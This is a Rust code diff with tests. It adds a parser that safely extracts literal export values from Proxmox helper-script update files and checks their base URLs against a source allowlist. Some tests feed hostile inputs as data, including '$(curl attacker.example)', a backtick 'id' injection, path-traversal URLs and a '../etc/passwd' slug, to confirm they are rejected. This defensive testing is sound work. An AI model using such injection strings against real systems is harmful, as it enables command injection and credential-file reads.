@@ -87,6 +87,22 @@ impl PhsSource {
         )
     }
 
+    /// The two canonical base forms a new-format entrypoint may carry in
+    /// `COMMUNITY_SCRIPTS_URL`: the CT prefixes minus the trailing `ct/`
+    /// segment and trailing slash. Derived from the prefix builders so the
+    /// forms always include `scripts_root`; never hand-compose these from
+    /// owner/repo/branch.
+    fn base_forms(&self) -> [String; 2] {
+        let strip = |prefix: String| {
+            prefix
+                .strip_suffix("ct/")
+                .unwrap_or(&prefix)
+                .trim_end_matches('/')
+                .to_string()
+        };
+        [strip(self.ct_prefix()), strip(self.ct_prefix_alt())]
+    }
+
     /// Canonical raw URL of the CT script for `slug`.
     pub fn ct_url(&self, slug: &str) -> String {
         format!("{}{slug}.sh", self.ct_prefix())
@@ -863,6 +879,70 @@ fn is_valid_deb_package(pkg: &str) -> bool {
     chars.all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '+' || c == '.' || c == '-')
 }
 
+/// Extract the literal value of `export {key}="value"` from shell content
+/// without evaluating any shell. Only whole-line literal assignments match:
+/// the line is trimmed, must start with `export {key}=`, one layer of
+/// matching single or double quotes is stripped, and any value containing
+/// shell metacharacters or whitespace is rejected. Returns the first
+/// accepted value.
+fn extract_export_literal(content: &str, key: &str) -> Option<String> {
+    /// Characters that indicate the value is not a plain literal (command
+    /// substitution, variable expansion, quoting tricks, globs, redirects).
+    /// Rejecting them keeps this a pure text extraction, never an eval.
+    const SHELL_METACHARACTERS: &[char] = &[
+        '$', '`', '\\', '"', '\'', ';', '&', '|', '(', ')', '<', '>', '{', '}', '*', '?', '~', '#',
+        '!', '=',
+    ];
+    let prefix = format!("export {key}=");
+    for line in content.lines() {
+        let trimmed = line.trim();
+        let Some(raw) = trimmed.strip_prefix(prefix.as_str()) else {
+            continue;
+        };
+        let value = if let Some(v) = raw.strip_prefix('"').and_then(|v| v.strip_suffix('"')) {
+            v
+        } else if let Some(v) = raw.strip_prefix('\'').and_then(|v| v.strip_suffix('\'')) {
+            v
+        } else {
+            raw
+        };
+        if value.is_empty() {
+            continue;
+        }
+        if value.contains(SHELL_METACHARACTERS) || value.chars().any(char::is_whitespace) {
+            tracing::trace!(key, "rejecting non-literal export value");
+            continue;
+        }
+        return Some(value.to_string());
+    }
+    None
+}
+
+/// Parse the new-format update entrypoint (community-scripts `core`
+/// generator): the file carries no literal CT URL; it composes one from
+/// `COMMUNITY_SCRIPTS_URL` and `UPDATE_SCRIPT_NAME` export lines. The base
+/// must equal (exactly) one canonical base form of a known source; on a
+/// match the emitted URL is rebuilt from the source table (`ct_url`), never
+/// taken from file text. An unknown base yields no match: the source
+/// allowlist is a security control.
+fn parse_new_format_entrypoint(content: &str) -> Option<PhsScript> {
+    let base = extract_export_literal(content, "COMMUNITY_SCRIPTS_URL")?;
+    let slug = extract_export_literal(content, "UPDATE_SCRIPT_NAME")?;
+    if !is_valid_slug(&slug) {
+        tracing::trace!("rejecting new-format entrypoint with invalid slug");
+        return None;
+    }
+    let base_trimmed = base.trim_end_matches('/');
+    let source = SOURCES
+        .iter()
+        .find(|source| source.base_forms().iter().any(|form| form == base_trimmed))?;
+    Some(PhsScript {
+        script_url: source.ct_url(&slug),
+        slug,
+        source,
+    })
+}
+
 /// Parse CT-script references out of the PHS `/usr/bin/update` file.
 ///
 /// Scans every line for CT-script URLs from any [`SOURCES`] entry, in both the
@@ -870,7 +950,9 @@ fn is_valid_deb_package(pkg: &str) -> bool {
 /// Deduplicates by bare slug — first occurrence wins, regardless of source
 /// (spec D4: bare-slug identity); within a single line, [`SOURCES`]
 /// declaration order decides, not textual order. Returned `script_url`s are
-/// normalised to the matched source's canonical raw form.
+/// normalised to the matched source's canonical raw form. When the literal
+/// scan finds nothing, a second pass extracts literal `export` variables to
+/// handle the new-format entrypoint that composes its URL at runtime.
 pub fn parse_phs_scripts(content: &str) -> Vec<PhsScript> {
     let mut scripts = Vec::new();
     let mut seen = std::collections::HashSet::new();
@@ -914,6 +996,16 @@ pub fn parse_phs_scripts(content: &str) -> Vec<PhsScript> {
                 }
             }
         }
+    }
+
+    // New-format entrypoint (community-scripts `core` generator): no literal
+    // CT URL appears in the file; it is composed from literal `export`
+    // variables. Run the extraction pass only when the literal scanner found
+    // nothing — both formats coexist across the fleet.
+    if scripts.is_empty()
+        && let Some(script) = parse_new_format_entrypoint(content)
+    {
+        scripts.push(script);
     }
 
     if scripts.is_empty() {
@@ -1702,6 +1794,181 @@ bash -c "$(curl -fsSL https://raw.githubusercontent.com/community-scripts/Proxmo
         assert_eq!(scripts.len(), 1);
         assert_eq!(scripts[0].slug, "uptrakit");
         assert_eq!(scripts[0].source.owner, "worried-networking");
+    }
+
+    // ── parse_new_format_entrypoint ──────────────────────────────────
+
+    /// Live-shape new-format update entrypoint (community-scripts `core`
+    /// generator): literal `export` lines and a CT URL composed as
+    /// `COMMUNITY_SCRIPTS_URL + "/ct/" + UPDATE_SCRIPT_NAME + ".sh"`. The
+    /// base value mirrors the live fleet (`github.com/<o>/<r>/raw/<b>` form).
+    const NEW_FORMAT_UPDATE_SCRIPT: &str = r#"#!/usr/bin/env bash
+set -euo pipefail
+export COMMUNITY_SCRIPTS_URL="https://github.com/community-scripts/ProxmoxVE/raw/main"
+export UPDATE_SCRIPT_NAME="paperless-ngx"
+export SCRIPT_SLUG="paperless-ngx"
+export PHS_SILENT="${PHS_SILENT:-0}"
+export APP="Paperless-ngx"
+bash <(curl -fsSL "$COMMUNITY_SCRIPTS_URL/ct/$UPDATE_SCRIPT_NAME.sh")
+"#;
+
+    #[test]
+    fn parse_new_format_entrypoint_emits_canonical_url() {
+        let scripts = parse_phs_scripts(NEW_FORMAT_UPDATE_SCRIPT);
+        assert_eq!(scripts.len(), 1);
+        assert_eq!(scripts[0].slug, "paperless-ngx");
+        // Canonical-URL invariant: the emitted URL is rebuilt from the static
+        // source table (raw form) even though the file carried the
+        // github.com/…/raw/… base.
+        assert_eq!(
+            scripts[0].script_url,
+            "https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main/ct/paperless-ngx.sh"
+        );
+    }
+
+    #[test]
+    fn parse_new_format_raw_base_form_matches() {
+        let content = NEW_FORMAT_UPDATE_SCRIPT.replace(
+            "https://github.com/community-scripts/ProxmoxVE/raw/main",
+            "https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main",
+        );
+        let scripts = parse_phs_scripts(&content);
+        assert_eq!(scripts.len(), 1);
+        assert_eq!(
+            scripts[0].script_url,
+            "https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main/ct/paperless-ngx.sh"
+        );
+    }
+
+    #[test]
+    fn parse_new_format_trailing_slash_base_matches() {
+        let content = NEW_FORMAT_UPDATE_SCRIPT.replace(
+            "https://github.com/community-scripts/ProxmoxVE/raw/main",
+            "https://github.com/community-scripts/ProxmoxVE/raw/main/",
+        );
+        assert_eq!(parse_phs_scripts(&content).len(), 1);
+    }
+
+    #[test]
+    fn parse_new_format_unknown_base_yields_nothing() {
+        // The source allowlist is a security control: an unknown base must
+        // not match, no matter how plausible it looks.
+        let content = NEW_FORMAT_UPDATE_SCRIPT.replace(
+            "https://github.com/community-scripts/ProxmoxVE/raw/main",
+            "https://github.com/attacker/ProxmoxVE/raw/main",
+        );
+        assert!(parse_phs_scripts(&content).is_empty());
+    }
+
+    #[test]
+    fn parse_new_format_traversal_base_rejected_by_exact_equality() {
+        // A starts_with/prefix comparison would accept this base; exact
+        // equality must reject it.
+        let content = NEW_FORMAT_UPDATE_SCRIPT.replace(
+            "https://github.com/community-scripts/ProxmoxVE/raw/main",
+            "https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main/ct/x/../../../a/b/main",
+        );
+        assert!(parse_phs_scripts(&content).is_empty());
+    }
+
+    #[test]
+    fn parse_new_format_non_literal_exports_rejected() {
+        for value in [
+            r#""$(curl attacker.example)""#,
+            r#""https://raw.githubusercontent.com/community-scripts/ProxmoxVE/${BRANCH}""#,
+            r#""https://a.example/`id`""#,
+            "https://a.example/x;y",
+            r#""https://a.example/x" extra"#,
+        ] {
+            let content = format!(
+                "export COMMUNITY_SCRIPTS_URL={value}\nexport UPDATE_SCRIPT_NAME=\"paperless-ngx\"\n"
+            );
+            assert!(
+                parse_phs_scripts(&content).is_empty(),
+                "value {value} must be rejected"
+            );
+        }
+    }
+
+    #[test]
+    fn parse_new_format_invalid_slug_rejected() {
+        let content = NEW_FORMAT_UPDATE_SCRIPT.replace(
+            r#"export UPDATE_SCRIPT_NAME="paperless-ngx""#,
+            r#"export UPDATE_SCRIPT_NAME="../etc/passwd""#,
+        );
+        assert!(parse_phs_scripts(&content).is_empty());
+    }
+
+    #[test]
+    fn parse_new_format_scripts_root_base_matches() {
+        // Base derivation must include scripts_root: the PVEHS source lives
+        // under scripts/pvehs.
+        let content = "export COMMUNITY_SCRIPTS_URL=\"https://raw.githubusercontent.com/worried-networking/uptrakit/main/scripts/pvehs\"\nexport UPDATE_SCRIPT_NAME=\"uptrakit-agent\"\n";
+        let scripts = parse_phs_scripts(content);
+        assert_eq!(scripts.len(), 1);
+        assert_eq!(
+            scripts[0].script_url,
+            "https://raw.githubusercontent.com/worried-networking/uptrakit/main/scripts/pvehs/ct/uptrakit-agent.sh"
+        );
+    }
+
+    #[test]
+    fn parse_new_format_bare_owner_repo_branch_base_rejected_for_scripts_root_source() {
+        // Guard against hand-composed base forms: if the forms were built
+        // from owner/repo/branch alone (without scripts_root), this WOULD
+        // match. It must not.
+        let content = "export COMMUNITY_SCRIPTS_URL=\"https://raw.githubusercontent.com/worried-networking/uptrakit/main\"\nexport UPDATE_SCRIPT_NAME=\"uptrakit-agent\"\n";
+        assert!(parse_phs_scripts(content).is_empty());
+    }
+
+    #[test]
+    fn literal_scan_wins_over_export_pass() {
+        // Mixed content: a literal CT URL is present, so the export pass
+        // never runs and the literal result stands alone.
+        let content = format!(
+            "{NEW_FORMAT_UPDATE_SCRIPT}\nbash -c \"$(curl -fsSL https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main/ct/sonarr.sh)\"\n"
+        );
+        let scripts = parse_phs_scripts(&content);
+        assert_eq!(scripts.len(), 1);
+        assert_eq!(scripts[0].slug, "sonarr");
+    }
+
+    #[test]
+    fn base_forms_derive_from_prefix_builders() {
+        let source = SOURCES
+            .iter()
+            .find(|s| !s.scripts_root.is_empty())
+            .expect("a scripts_root source exists in SOURCES");
+        let forms = source.base_forms();
+        assert_eq!(
+            forms[0],
+            "https://raw.githubusercontent.com/worried-networking/uptrakit/main/scripts/pvehs"
+        );
+        assert_eq!(
+            forms[1],
+            "https://github.com/worried-networking/uptrakit/raw/main/scripts/pvehs"
+        );
+    }
+
+    #[test]
+    fn every_source_base_form_survives_export_extraction() {
+        // Guard against future SOURCES edits: `extract_export_literal` rejects
+        // values containing any SHELL_METACHARACTERS char (e.g. `~ # = { }`).
+        // A base form carrying one would silently never match a new-format
+        // file. Assert every canonical base round-trips through the extractor.
+        // (Current bases hold only `: / . -`, none of which are rejected.)
+        for source in SOURCES {
+            for form in source.base_forms() {
+                let content = format!(
+                    "export COMMUNITY_SCRIPTS_URL=\"{form}\"\nexport UPDATE_SCRIPT_NAME=\"x\"\n"
+                );
+                assert_eq!(
+                    extract_export_literal(&content, "COMMUNITY_SCRIPTS_URL").as_deref(),
+                    Some(form.as_str()),
+                    "SOURCES base form {form} must survive export extraction; a metacharacter in a base silently breaks new-format matching"
+                );
+            }
+        }
     }
 
     // ── slug_to_display_name ────────────────────────────────────────
